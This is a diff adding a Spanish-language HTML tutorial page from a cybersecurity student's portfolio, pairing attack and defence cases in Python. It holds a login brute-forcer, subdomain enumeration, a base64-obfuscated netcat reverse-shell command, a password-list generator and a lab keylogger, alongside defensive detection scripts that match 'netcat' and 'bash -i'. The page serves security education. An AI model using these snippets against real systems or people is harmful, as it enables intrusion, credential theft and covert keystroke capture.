@@ -1,0 +1,156 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8">
+  <title>Casos Reales de Ataque y Defensa con Python</title>
+  <style>
+    body { font-family: 'Segoe UI', sans-serif; margin: 40px; background: #f9f9f9; color: #111; line-height: 1.75; }
+    h1, h2, h3 { color: #b71c1c; }
+    code { background: #eee; padding: 2px 6px; border-radius: 4px; font-family: monospace; }
+    pre { background: #f0f0f0; padding: 12px; border-left: 4px solid #b71c1c; overflow-x: auto; border-radius: 5px; }
+    .case { margin-bottom: 50px; }
+    .tip { background: #fff3e0; border-left: 5px solid #ff9800; padding: 15px; border-radius: 5px; }
+  </style>
+</head>
+<body>
+  <h1>Casos Reales de Ataque y Defensa usando Python</h1>
+
+  <div class="case">
+    <h2>1. Fuerza bruta a formulario de login</h2>
+    <p>Python puede automatizar intentos de login contra aplicaciones vulnerables.</p>
+    <pre><code>import requests
+
+url = "http://victima.com/login"
+usuarios = ["admin", "user", "test"]
+passwords = ["1234", "admin", "password"]
+
+for u in usuarios:
+    for p in passwords:
+        r = requests.post(url, data={"user": u, "pass": p})
+        if "Bienvenido" in r.text:
+            print(f"[+] Credencial válida: {u}:{p}")</code></pre>
+    <div class="tip">
+      <strong>Defensa:</strong> implementar bloqueo tras 3 intentos, captcha, o detección de patrones inusuales en logs.<br>
+      Python también puede usarse del lado defensor para auditar intentos repetidos y generar alertas.
+    </div>
+  </div>
+
+  <div class="case">
+    <h2>2. Análisis de tráfico DNS en red interna</h2>
+    <p>Python puede inspeccionar tráfico sospechoso en tiempo real con scapy.</p>
+    <pre><code>from scapy.all import *
+
+def analizar(pkt):
+    if pkt.haslayer(DNS) and pkt.getlayer(DNS).qr == 0:
+        print("[!] DNS query:", pkt[DNSQR].qname.decode())
+
+sniff(filter="udp port 53", prn=analizar)</code></pre>
+    <div class="tip">
+      <strong>Aplicación Blue Team:</strong> detectar exfiltración de datos por DNS tunneling.
+    </div>
+  </div>
+
+  <div class="case">
+    <h2>3. Detección de movimiento lateral (SMB)</h2>
+    <p>Uso de logs + Python para detectar conexiones entre hosts internos inesperadas.</p>
+    <pre><code># Analizar logs de red
+with open("conexiones.log") as f:
+    for linea in f:
+        if "smb" in linea and "host_admin" not in linea:
+            print("[!] Conexión sospechosa detectada:", linea)</code></pre>
+  </div>
+
+  <div class="case">
+    <h2>4. Descubrimiento de subdominios</h2>
+    <p>Herramienta ofensiva básica para recolección en fase de footprinting.</p>
+    <pre><code>import requests
+
+with open("subdominios.txt") as f:
+    for sub in f:
+        url = f"http://{sub.strip()}.empresa.com"
+        try:
+            r = requests.get(url)
+            if r.status_code == 200:
+                print("[+] Subdominio activo:", url)
+        except: pass</code></pre>
+  </div>
+
+  <div class="case">
+    <h2>5. Bloqueo automatizado de IPs maliciosas</h2>
+    <p>Python como parte de una defensa activa basada en logs.</p>
+    <pre><code>from subprocess import call
+
+with open("log_fallos.txt") as f:
+    for linea in f:
+        if "LOGIN FALLIDO" in linea:
+            ip = linea.split("IP:")[1].strip()
+            call(["iptables", "-A", "INPUT", "-s", ip, "-j", "DROP"])</code></pre>
+    <div class="tip">
+      <strong>Nota:</strong> en sistemas en producción, esto debería controlarse con listas blancas/limpiezas automáticas.
+    </div>
+  </div>
+
+  <div class="case">
+    <h2>6. Payload en base64 reversible</h2>
+    <pre><code>import base64
+
+# Ofuscación
+original = "nc -e /bin/bash 10.0.0.1 4444"
+payload = base64.b64encode(original.encode()).decode()
+print("Payload:", payload)
+
+# Decodificación
+print(base64.b64decode(payload).decode())</code></pre>
+    <div class="tip">
+      <strong>Blue Team:</strong> buscar patrones base64 en logs para detectar posibles comandos maliciosos escondidos.
+    </div>
+  </div>
+
+  <div class="case">
+    <h2>7. Generador de diccionarios de contraseñas</h2>
+    <pre><code>from itertools import product
+
+charset = "abc123"
+longitud = 4
+for c in product(charset, repeat=longitud):
+    print("".join(c))</code></pre>
+    <div class="tip">
+      <strong>Aplicación:</strong> generar diccionarios controlados para pruebas en entornos propios.
+    </div>
+  </div>
+
+  <div class="case">
+    <h2>8. Caza de procesos sospechosos en sistemas Linux</h2>
+    <pre><code>import os
+
+procesos = os.popen("ps aux").read()
+for linea in procesos.splitlines():
+    if "netcat" in linea or "bash -i" in linea:
+        print("[!] Proceso sospechoso:", linea)</code></pre>
+    <p>Puede integrarse en scripts de monitorización periódica.</p>
+  </div>
+
+  <div class="case">
+    <h2>9. Keylogger de laboratorio</h2>
+    <pre><code># Solo para pruebas éticas/controladas
+from pynput import keyboard
+
+with open("log_teclas.txt", "a") as f:
+    def pulsada(tecla):
+        f.write(str(tecla) + "\n")
+
+    with keyboard.Listener(on_press=pulsada) as listener:
+        listener.join()</code></pre>
+  </div>
+
+  <div class="tip">
+    <h2>Conclusión</h2>
+    <p>Python permite tanto simular como detectar actividades ofensivas. La clave está en el uso ético, formativo y responsable de estas herramientas para mejorar nuestras defensas y preparar a profesionales capaces de proteger sistemas críticos.</p>
+  </div>
+   <p><strong>
+© 2026 [sualba.dev] Todos los derechos reservados
+
+Este material forma parte de mi portfolio profesional y ha sido desarrollado como parte de mi formación en ciberseguridad. 
+</strong></p>
+</body>
+</html>
